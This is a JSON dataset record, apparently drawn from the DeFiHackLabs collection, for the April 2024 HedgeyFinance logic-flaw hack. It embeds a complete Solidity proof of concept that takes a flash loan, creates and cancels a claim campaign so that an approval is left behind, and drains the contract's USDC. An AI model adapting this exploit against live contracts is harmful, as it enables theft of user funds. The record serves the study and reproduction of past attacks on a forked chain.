@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240419_hedgeyfinance",
+  "slug": "hedgeyfinance_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "HedgeyFinance",
+  "attack_date": "2024-04-19",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "HedgeyFinance - Logic Flaw - Lost: 48M USD - Lost: 48M USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 48M USD\n// Attacker : https://etherscan.io/address/0xDed2b1a426E1b7d415A40Bcad44e98F47181dda2\n// Attack Contract : https://etherscan.io/address/0xC793113F1548B97E37c409f39244EE44241bF2b3\n// Vulnerable Contract : https://etherscan.io/address/0xBc452fdC8F851d7c5B72e1Fe74DFB63bb793D511\n// Attack Tx : https://etherscan.io/tx/0x2606d459a50ca4920722a111745c2eeced1d8a01ff25ee762e22d5d4b1595739\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xBc452fdC8F851d7c5B72e1Fe74DFB63bb793D511#code\n\n// @Analysis\n// Post-mortem : https://medium.com/@CUBE3AI/hedgey-finance-hack-detected-by-cube3-ai-minutes-before-exploit-1f500e7052d4\n// Twitter Guy : https://twitter.com/Cube3AI/status/1781294512716820918\n// Hacking God :\n\nenum TokenLockup {\n    Unlocked,\n    Locked,\n    Vesting\n}\n\nstruct Campaign {\n    address manager;\n    address token;\n    uint256 amount;\n    uint256 end;\n    TokenLockup tokenLockup;\n    bytes32 root;\n}\n\nstruct Donation {\n    address tokenLocker;\n    uint256 amount;\n    uint256 rate;\n    uint256 start;\n    uint256 cliff;\n    uint256 period;\n}\n\nstruct ClaimLockup {\n    address tokenLocker;\n    uint256 start;\n    uint256 cliff;\n    uint256 period;\n    uint256 periods;\n}\n\ninterface IClaimCampaigns {\n    function createLockedCampaign(\n        bytes16 id,\n        Campaign memory campaign,\n        ClaimLockup memory claimLockup,\n        Donation memory donation\n    ) external;\n\n    function cancelCampaign(\n        bytes16 campaignId\n    ) external;\n}\n\ncontract HedgeyFinance is Test {\n    uint256 blocknumToForkFrom = 19_687_890 - 1;\n\n    IBalancerVault private constant BalancerVault = IBalancerVault(0xBA12222222228d8Ba445958a75a0704d566BF2C8);\n    IERC20 private constant USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n\n    // HedgeyFinance\n    IClaimCampaigns private constant HedgeyFinance = IClaimCampaigns(0xBc452fdC8F851d7c5B72e1Fe74DFB63bb793D511);\n\n    // Stolen money 1.305.000 USD\n    uint256 loan = 1_305_000 * 1e6;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n\n        vm.label(address(USDC), \"USDC\");\n        vm.label(address(BalancerVault), \"BalancerVault\");\n    }\n\n    function testExploit() public {\n        deal(address(this), 0 ether);\n        emit log_named_decimal_uint(\"Attacker USDC balance before exploit\", address(this).balance, 18);\n\n        address[] memory tokens = new address[](1);\n        tokens[0] = address(USDC);\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = loan;\n\n        BalancerVault.flashLoan(address(this), tokens, amounts, \"\");\n\n        // At this point we have an Approval\n        uint256 HedgeyFinance_balance = USDC.balanceOf(address(HedgeyFinance));\n        USDC.transferFrom(address(HedgeyFinance), address(this), HedgeyFinance_balance);\n\n        emit log_named_decimal_uint(\n            \"Attacker USDC balance after exploit\", USDC.balanceOf(address(this)), USDC.decimals()\n        );\n    }\n\n    function receiveFlashLoan(\n        address[] memory,\n        uint256[] memory amounts,\n        uint256[] memory fees,\n        bytes memory\n    ) external payable {\n        // Start new campage\n        USDC.approve(address(HedgeyFinance), loan);\n\n        // Id\n        bytes16 campaign_id = 0x00000000000000000000000000000001;\n\n        Campaign memory campaign;\n        campaign.manager = address(this);\n        campaign.token = address(USDC);\n        campaign.amount = loan;\n        campaign.end = 3_133_666_800;\n        campaign.tokenLockup = TokenLockup.Locked;\n        campaign.root = \"\"; // 0x0000000000000000000000000000000000000000000000000000000000000000\n\n        ClaimLockup memory claimLockup;\n        claimLockup.tokenLocker = address(this);\n        claimLockup.start = 0;\n        claimLockup.cliff = 0;\n        claimLockup.period = 0;\n        claimLockup.periods = 0;\n\n        Donation memory donation;\n        donation.tokenLocker = address(this);\n        donation.amount = 0;\n        donation.rate = 0;\n        donation.start = 0;\n        donation.start = 0;\n        donation.cliff = 0;\n        donation.period = 0;\n\n        HedgeyFinance.createLockedCampaign(campaign_id, campaign, claimLockup, donation);\n\n        HedgeyFinance.cancelCampaign(campaign_id);\n\n        // pay back the FlashLoan\n        USDC.transfer(address(BalancerVault), loan);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/HedgeyFinance_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "48M USD"
+  }
+}
